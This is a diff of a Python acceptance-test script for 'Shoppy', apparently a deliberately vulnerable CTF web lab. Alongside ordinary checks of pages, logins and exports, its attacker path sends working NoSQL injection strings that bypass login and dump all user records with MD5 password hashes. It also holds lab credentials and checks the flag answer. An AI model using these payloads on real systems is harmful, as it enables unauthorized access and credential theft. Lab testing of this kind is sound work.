@@ -1,10 +1,11 @@
 #!/usr/bin/env python3
-"""Acceptance tests for the Shoppy Web Lab (Seed, normal business, and external E2E)."""
+"""HTTP acceptance tests for Shoppy's Web-only scope."""
 from __future__ import annotations
 
 import hashlib
 import json
 import os
+import re
 import sys
 import urllib.error
 import urllib.parse
@@ -38,88 +39,81 @@ def fetch(opener, url: str, method: str = "GET", data: bytes | None = None, head
 def main() -> None:
     base_url = os.environ.get("SHOPPY_URL", "http://127.0.0.1:18080").rstrip("/")
     manifest_path = Path(os.environ.get("MANIFEST_PATH", "labs/shoppy/flags/manifest.json"))
+    challenge_path = Path(os.environ.get("CHALLENGE_PATH", "challenges/shoppy/Shoppy 电商后台.md"))
     manifest = json.loads(manifest_path.read_text(encoding="utf-8"))
     expected_flag = manifest["flags"][0]["value"]
 
-    # 1. Health & public landing page (Seed check)
-    opener, _ = make_client(follow_redirects=True)
+    challenge = challenge_path.read_text(encoding="utf-8")
+    quiz_answers = re.findall(r'^answer:\s*"([^"]+)"\s*$', challenge, flags=re.MULTILINE)
+    assert expected_flag in quiz_answers, "Challenge Flag answer does not match Manifest"
+    assert "TTP{default" not in challenge, "placeholder Flag remains in Challenge"
+
+    # Health and original public wait page.
+    opener, _ = make_client()
     status, _, body = fetch(opener, f"{base_url}/healthz")
     assert status == 200 and '"mongodb":"ok"' in body.replace(" ", ""), f"healthz failed: {status} {body}"
 
     status, _, body = fetch(opener, f"{base_url}/")
     assert status == 200, f"GET / failed: {status}"
-    assert "Shoppy Wait Page" in body, "missing page title"
-    assert "Studio Wireless Headphones" in body, "missing seeded product on landing page"
-    assert "2 people waiting for launch." in body, f"unexpected initial subscriber count in body"
-    assert expected_flag not in body, "flag leaked on public landing page"
+    assert "Shoppy Wait Page" in body and "SHOPPY" in body, "original wait page structure missing"
+    assert "Shoppy beta coming soon" in body, "original wait-page copy missing"
+    assert "Notify Me" not in body and "subscriber" not in body.lower(), "invented waitlist UI remains"
+    assert expected_flag not in body, "Flag leaked on public landing page"
 
-    # Static assets locally served (no external CDN)
-    for asset in ("/css/bootstrap.min.css", "/css/shoppy.css", "/js/bootstrap.bundle.min.js", "/js/countdown.js"):
+    for asset in ("/css/shoppy.css", "/js/main.js"):
         st, _, _ = fetch(opener, f"{base_url}{asset}")
         assert st == 200, f"static asset {asset} failed: {st}"
 
-    # 2. Unauthenticated access boundaries
+    # Protected pages must not be reachable before authentication.
     no_redir, _ = make_client(follow_redirects=False)
     for protected in ("/admin", "/admin/search-users"):
         st, hdrs, _ = fetch(no_redir, f"{base_url}{protected}")
         assert st == 302 and hdrs.get("Location", "").endswith("/login"), f"{protected} should redirect to /login, got {st}"
 
     st, _, _ = fetch(opener, f"{base_url}/exports/export-search.json")
-    assert st == 404, f"export-search.json should not exist before search, got {st}"
+    assert st == 404, f"export should not exist before a user search, got {st}"
 
-    # 3. Normal business flows: subscribe + valid login + add product + normal search
-    sub_data = urllib.parse.urlencode({"email": "normal.tester@shoppy.test"}).encode()
-    st, _, body = fetch(opener, f"{base_url}/subscribe", method="POST", data=sub_data)
-    assert st == 200 and "You are on the early-access list" in body, f"subscribe failed: {st}"
-    assert "3 people waiting for launch." in body, "subscriber count did not increment"
+    # Normal authenticated business flow: a valid user can view the product catalogue and search one user.
+    normal, _ = make_client()
+    login = urllib.parse.urlencode({"username": "josh", "password": "remembermethisway"}).encode()
+    st, _, body = fetch(normal, f"{base_url}/login", method="POST", data=login)
+    assert st == 200 and "Products of Shoppy App" in body, "normal user login failed"
+    for product in ("PC", "Smartphone", "Backpack", "Jacket", "Ventilator", "Controller"):
+        assert product in body, f"missing original product: {product}"
+    assert "1145$" in body and "200$" in body, "original product prices missing"
+    assert "Add Pre-launch Product" not in body, "invented product management UI remains"
 
-    # Wrong credentials must fail
-    bad_login = urllib.parse.urlencode({"username": "admin", "password": "wrongpassword"}).encode()
-    st, _, body = fetch(opener, f"{base_url}/login", method="POST", data=bad_login)
-    assert st == 200 and "Wrong Credentials" in body, f"wrong login did not show error: {st}"
+    st, _, body = fetch(normal, f"{base_url}/admin/search-users?username=admin")
+    assert st == 200 and "Download export" in body, "normal single-user search failed"
+    st, _, raw = fetch(normal, f"{base_url}/exports/export-search.json")
+    assert st == 200, f"normal export failed: {st}"
+    admin_export = json.loads(raw)
+    assert len(admin_export) == 1 and admin_export[0]["username"] == "admin", "normal export should contain only admin"
+    assert admin_export[0]["password"] == "23c6877d9e2b564ef8b32c3a23de27b2", "original admin hash mismatch"
 
-    # Valid credentials login (josh / remembermethisway)
-    norm_opener, _ = make_client(follow_redirects=True)
-    good_login = urllib.parse.urlencode({"username": "josh", "password": "remembermethisway"}).encode()
-    st, _, body = fetch(norm_opener, f"{base_url}/login", method="POST", data=good_login)
-    assert st == 200 and "Shoppy Admin" in body and "Signed in as <strong>josh</strong>" in body, "normal login failed"
-
-    # Add pre-launch product
-    prod_data = urllib.parse.urlencode({
-        "sku": "SHP-TST-999",
-        "name": "USB-C Dock Hub",
-        "category": "Accessories",
-        "price": "59.50",
+    # External player path: NoSQLi login bypass -> NoSQLi user search -> exported TTP Flag.
+    attacker, _ = make_client()
+    bypass = urllib.parse.urlencode({
+        "username": "admin' || 'a'=='a",
+        "password": "not-the-password",
     }).encode()
-    st, _, body = fetch(norm_opener, f"{base_url}/admin/products", method="POST", data=prod_data)
-    assert st == 200 and "USB-C Dock Hub" in body, "normal product creation failed"
-
-    # Normal single-user search
-    st, _, body = fetch(norm_opener, f"{base_url}/admin/search-users?username=admin")
-    assert st == 200 and "Export Ready" in body and "1 record(s) matched." in body, "normal user search failed"
-
-    # 4. External player path E2E: NoSQLi auth bypass -> search-users dump -> crackable josh MD5 -> exact Flag
-    atk_opener, _ = make_client(follow_redirects=True)
-    bypass_payload = urllib.parse.urlencode({"username": "admin' || 'a'=='a", "password": "invalid"}).encode()
-    st, _, body = fetch(atk_opener, f"{base_url}/login", method="POST", data=bypass_payload)
-    assert st == 200 and "Shoppy Admin" in body, "NoSQLi auth bypass failed"
+    st, _, body = fetch(attacker, f"{base_url}/login", method="POST", data=bypass)
+    assert st == 200 and "Products of Shoppy App" in body, "NoSQLi authentication bypass failed"
 
     dump_query = urllib.parse.quote("' || '1'=='1")
-    st, _, body = fetch(atk_opener, f"{base_url}/admin/search-users?username={dump_query}")
-    assert st == 200 and "2 record(s) matched." in body, f"NoSQLi user dump failed: {st}"
-
-    st, _, export_raw = fetch(atk_opener, f"{base_url}/exports/export-search.json")
+    st, _, body = fetch(attacker, f"{base_url}/admin/search-users?username={dump_query}")
+    assert st == 200 and "Download export" in body, f"NoSQLi user search failed: {st}"
+    st, _, export_raw = fetch(attacker, f"{base_url}/exports/export-search.json")
     assert st == 200, f"failed to fetch export-search.json: {st}"
     exported = json.loads(export_raw)
-    assert len(exported) == 2, f"expected 2 users in export, got {len(exported)}"
+    assert len(exported) == 2, f"expected 2 user records, got {len(exported)}"
 
-    by_user = {u["username"]: u for u in exported}
-    assert "admin" in by_user and "josh" in by_user, "missing admin/josh in export"
-    expected_josh_md5 = hashlib.md5(b"remembermethisway").hexdigest()
-    assert by_user["josh"]["password"] == expected_josh_md5, "josh MD5 hash mismatch"
-    assert expected_flag in by_user["josh"].get("notes", ""), "exact web flag not found in josh export record"
+    by_user = {user["username"]: user for user in exported}
+    assert set(by_user) == {"admin", "josh"}, "exported usernames differ from original Shoppy data"
+    assert by_user["josh"]["password"] == hashlib.md5(b"remembermethisway").hexdigest(), "josh MD5 hash mismatch"
+    assert expected_flag in by_user["josh"].get("notes", ""), "TTP Flag missing from exported josh record"
 
-    print("ALL_SHOPPY_TESTS_PASSED")
+    print("ALL_SHOPPY_HTTP_TESTS_PASSED")
 
 
 if __name__ == "__main__":
